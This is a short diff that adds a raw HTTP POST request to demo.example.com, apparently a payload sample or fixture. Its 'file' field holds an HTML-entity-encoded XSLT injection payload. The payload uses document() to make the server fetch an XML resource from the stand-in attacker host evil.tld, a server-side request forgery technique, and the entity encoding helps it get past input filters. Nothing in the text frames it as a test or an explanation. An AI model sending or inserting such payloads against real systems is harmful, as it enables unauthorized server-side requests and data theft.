@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 161
+Connection: close
+
+file=&#x3C;xsl:template match=&#x22;/&#x22;&#x3E;&#x3C;xsl:copy-of select=&#x22;document(&#x27;http://evil.tld/x.xml&#x27;)&#x22;/&#x3E;&#x3C;/xsl:template&#x3E;
